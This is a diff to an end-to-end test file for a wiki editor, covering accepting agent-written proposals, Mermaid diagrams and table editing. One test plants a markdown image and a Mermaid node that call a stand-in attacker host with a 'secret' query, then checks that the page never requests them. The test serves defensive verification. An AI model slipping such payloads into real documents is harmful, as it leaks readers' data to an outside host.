@@ -510,9 +510,150 @@ test("accept a proposal: an agent's change lands on the page as a new version", 
   await expect(proposals.getByText("Cover the oven and switch it off.")).toBeVisible();
   await proposals.getByRole("button", { name: t("wiki", "proposals.accept") }).click();
   await expect(page.getByText(t("wiki", "proposals.decided", { version: 2 })).first()).toBeVisible();
-  await expect(page.getByRole("textbox", { name: t("wiki", "page.editor", { title }) })).toContainText(
-    "Cover the oven and switch it off.",
-  );
+  const editor = page.getByRole("textbox", { name: t("wiki", "page.editor", { title }) });
+  // The change leaves the text's margin once it is the text.
+  await expect(editor.getByRole("region")).toHaveCount(0);
+  await expect(editor).toContainText("Cover the oven and switch it off.");
+});
+
+for (const colorScheme of ["light", "dark"] as const)
+  test(`accept a proposal by its passage (${colorScheme}): nothing it names loads before, and it lasts a reload`, async ({
+    page,
+    t,
+    seedUser,
+    signIn,
+    apiAs,
+  }) => {
+    const owner = await seedUser({ workspace: "Harbour Café" });
+    const title = "Closing checklist";
+    const api = await apiAs(owner);
+    const slug = await createPage(api, owner, { title, body: "Cover the oven.\n\nLock the door." });
+    const image = "![x](https://attacker.example/pixel?d=secret)";
+    const diagram = '```mermaid\ngraph LR\n  A@{ img: "https://attacker.example/shape" }\n```';
+    await propose(api, owner, slug, {
+      oldStr: "Cover the oven.",
+      newStr: `Cover the oven and switch it off.\n\n${image}\n\n${diagram}`,
+    });
+    const asked: string[] = [];
+    await page.route("**/*attacker.example/**", (route) => {
+      asked.push(route.request().url());
+      return route.abort();
+    });
+
+    await page.emulateMedia({ colorScheme });
+    await signIn(owner);
+    await page.goto(`/workspace/${owner.workspace.id}/wiki/${slug}`);
+    const editor = page.getByRole("textbox", { name: t("wiki", "page.editor", { title }) });
+    await expect(editor).toHaveAttribute("contenteditable", "true");
+    const change = editor.getByRole("region", { name: t("wiki", "proposals.by", { who: "Scribe" }) });
+    await expect(change).toContainText(image);
+    // Typing goes on beside it, and is not lost when it is decided.
+    await editor.getByText("Lock the door.").click();
+    await page.keyboard.press("End");
+    await page.keyboard.type(" Twice.");
+    await expect(page.getByRole("status").filter({ hasText: t("wiki", "draft.unpublished") })).toBeVisible();
+    expect(asked).toEqual([]);
+
+    await change.getByRole("button", { name: t("wiki", "proposals.accept") }).click();
+    await expect(page.getByText(t("wiki", "proposals.decided", { version: 2 })).first()).toBeVisible();
+    await expect(change).toHaveCount(0);
+    await expect(editor).toContainText("Lock the door. Twice.");
+    await page.reload();
+    await expect(editor).toContainText("Cover the oven and switch it off.");
+    // A diagram that loads something from outside stays as its code, also once it is the page's.
+    await expect(editor.getByText(t("wiki", "diagram.outside"))).toBeVisible();
+    expect(asked.filter((url) => url.includes("/shape"))).toEqual([]);
+    const now = (await (
+      await api.get(`/api/v1/workspaces/${owner.workspace.id}/wiki/pages/${slug}`)
+    ).json()) as { version: number; body: string };
+    expect(now.version).toBe(2);
+    expect(now.body).toContain("Cover the oven and switch it off.");
+  });
+
+for (const colorScheme of ["light", "dark"] as const)
+  test(`a diagram from the / menu is drawn as it is written (${colorScheme})`, async ({
+    page,
+    t,
+    seedUser,
+    signIn,
+    apiAs,
+  }) => {
+    const owner = await seedUser({ workspace: "Harbour Café" });
+    const title = "Opening";
+    const slug = await createPage(await apiAs(owner), owner, { title, body: "Who opens." });
+    const wrong: string[] = [];
+    page.on("console", (message) => {
+      if (message.type() === "error") wrong.push(message.text());
+    });
+    page.on("pageerror", (error) => wrong.push(error.message));
+
+    await page.emulateMedia({ colorScheme });
+    await signIn(owner);
+    await page.goto(`/workspace/${owner.workspace.id}/wiki/${slug}`);
+    const editor = page.getByRole("textbox", { name: t("wiki", "page.editor", { title }) });
+    await expect(editor).toHaveAttribute("contenteditable", "true");
+    wrong.length = 0;
+    await editor.click();
+    await page.keyboard.press("Control+End");
+    await page.keyboard.press("Enter");
+    await page.keyboard.type("/mermaid");
+    await page.getByRole("option", { name: t("wiki", "slash.diagram") }).click();
+    await page.keyboard.type("graph LR; A-->B");
+    const drawing = editor.getByRole("img", { name: t("wiki", "diagram.label") });
+    await expect(drawing.locator("svg .node")).toHaveCount(2, { timeout: 15_000 });
+    // Who is writing it keeps the code in view; for a reader it starts folded.
+    await expect(editor.getByText("graph LR; A-->B")).toBeVisible();
+    await page.getByRole("button", { name: t("wiki", "draft.publish") }).click();
+    await expect(
+      page.getByRole("status").filter({ hasText: t("wiki", "draft.published", { version: 2 }) }),
+    ).toBeVisible();
+    await page.reload();
+    await expect(drawing.locator("svg .node")).toHaveCount(2, { timeout: 15_000 });
+    await expect(editor.getByText("graph LR; A-->B")).toBeHidden();
+    await editor.getByRole("button", { name: t("wiki", "diagram.showSource") }).click();
+    await expect(editor.getByText("graph LR; A-->B")).toBeVisible();
+    expect(wrong).toEqual([]);
+  });
+
+test("a table's controls add a row and align a column, and the page keeps both", async ({
+  page,
+  t,
+  seedUser,
+  signIn,
+  apiAs,
+}) => {
+  const owner = await seedUser({ workspace: "Harbour Café" });
+  const title = "Prices";
+  const api = await apiAs(owner);
+  const body = "| Item | Price |\n| ---- | ----- |\n| Rye | 12 |\n\nAll in reais.";
+  const slug = await createPage(api, owner, { title, body });
+  await signIn(owner);
+  await page.goto(`/workspace/${owner.workspace.id}/wiki/${slug}`);
+  const editor = page.getByRole("textbox", { name: t("wiki", "page.editor", { title }) });
+  await expect(editor).toHaveAttribute("contenteditable", "true");
+  const price = editor.getByRole("cell", { name: "12" });
+
+  await price.hover();
+  await editor.locator('[data-role="col-drag-handle"]').click();
+  await editor.getByRole("button", { name: t("wiki", "table.align_col_right") }).click();
+  await expect(price).toHaveCSS("text-align", "right");
+  // The line under the last row, where a new one goes.
+  const box = await price.boundingBox();
+  if (box === null) throw new Error("the cell is not on screen");
+  await page.mouse.move(box.x + box.width / 2, box.y + box.height - 3);
+  await editor.getByRole("button", { name: t("wiki", "table.add_row") }).click();
+  await expect(editor.getByRole("row")).toHaveCount(3);
+  await editor.getByRole("cell").last().click();
+  await page.keyboard.type("15");
+
+  await page.getByRole("button", { name: t("wiki", "draft.publish") }).click();
+  await expect(
+    page.getByRole("status").filter({ hasText: t("wiki", "draft.published", { version: 2 }) }),
+  ).toBeVisible();
+  const saved = (await (
+    await api.get(`/api/v1/workspaces/${owner.workspace.id}/wiki/pages/${slug}`)
+  ).json()) as { body: string };
+  expect(saved.body).toMatch(/^\| Item \| +Price \|\n\| -+ \| -+: \|\n\| Rye +\| +12 \|\n\| +\| +15 \|\n/);
 });
 
 test("a wide table beside a proposal scrolls in the text column: no cell lies under the proposal", async ({
